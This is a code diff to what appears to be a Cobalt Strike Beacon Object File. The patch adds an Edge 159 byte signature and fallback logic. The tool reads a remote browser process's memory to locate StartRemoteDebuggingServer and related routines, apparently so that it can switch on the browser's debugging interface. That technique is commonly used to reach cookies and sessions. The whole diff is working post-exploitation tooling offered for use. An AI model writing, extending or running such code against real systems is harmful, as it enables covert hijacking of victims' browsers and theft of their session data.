@@ -263,6 +263,23 @@ static const uint8_t EDGE_START_MASK[] = {
     1,1,1,1,1
 };
 
+/* Edge 159.0.4402.55: the internal server allocation grew to 0xA8.
+ * Keep the older signature intact; both patterns must resolve uniquely. */
+static const uint8_t EDGE_159_START_SIG[] = {
+    0x41, 0x57, 0x41, 0x56, 0x41, 0x54, 0x56, 0x57,
+    0x55, 0x53, 0x48, 0x83, 0xEC, 0x50,
+    0x44, 0x89, 0xCD, 0x4C, 0x89, 0xC3,
+    0x48, 0x89, 0xD7, 0x48, 0x89, 0xCE,
+    0x48, 0x8B, 0x05, 0x00, 0x00, 0x00, 0x00,
+    0x48, 0x31, 0xE0, 0x48, 0x89, 0x44, 0x24, 0x48,
+    0xE8, 0x00, 0x00, 0x00, 0x00,
+    0x4C, 0x8B, 0x70, 0x08, 0x4D, 0x85, 0xF6, 0x0F, 0x84,
+    0x00, 0x00, 0x00, 0x00,
+    0xB9, 0xA8, 0x00, 0x00, 0x00
+};
+_Static_assert(sizeof(EDGE_159_START_SIG) == sizeof(EDGE_START_MASK),
+               "Edge 159 start signature/mask length mismatch");
+
 static const uint8_t CHROME_START_SIG[] = {
     0x41, 0x57, 0x41, 0x56, 0x56, 0x57, 0x55, 0x53,
     0x48, 0x83, 0xEC, 0x48,
@@ -784,6 +801,13 @@ static BOOL ResolveSymbolsRuntime(HANDLE hProcess, uintptr_t module_base, const 
 
     start_hits = CountRemoteSignatureHits(
         hProcess, text_base, text_size, target->start_sig, target->start_mask, target->start_sig_len, start_server);
+    if (start_hits == 0 && target->browser_name[0] == 'e') {
+        start_hits = CountRemoteSignatureHits(
+            hProcess, text_base, text_size, EDGE_159_START_SIG, EDGE_START_MASK,
+            sizeof(EDGE_159_START_SIG), start_server);
+        if (start_hits == 1)
+            BeaconPrintf(CALLBACK_OUTPUT, "[*] matched Edge 159 start routine");
+    }
     if (start_hits == 0 || !*start_server) {
         BeaconPrintf(CALLBACK_ERROR, "[-] StartRemoteDebuggingServer signature not found");
         return FALSE;
@@ -797,6 +821,10 @@ static BOOL ResolveSymbolsRuntime(HANDLE hProcess, uintptr_t module_base, const 
 
     *chrome_new = (uintptr_t)ResolveCallAfterMovEcxImmediate(
         hProcess, *start_server, 0x90, text_base, text_size);
+    if (!*chrome_new && target->browser_name[0] == 'e') {
+        *chrome_new = (uintptr_t)ResolveCallAfterMovEcxImmediate(
+            hProcess, *start_server, 0xA8, text_base, text_size);
+    }
     if (!*chrome_new) {
         if (target->browser_name[0] == 'e') {
             new_hits = CountRemoteSignatureHits(
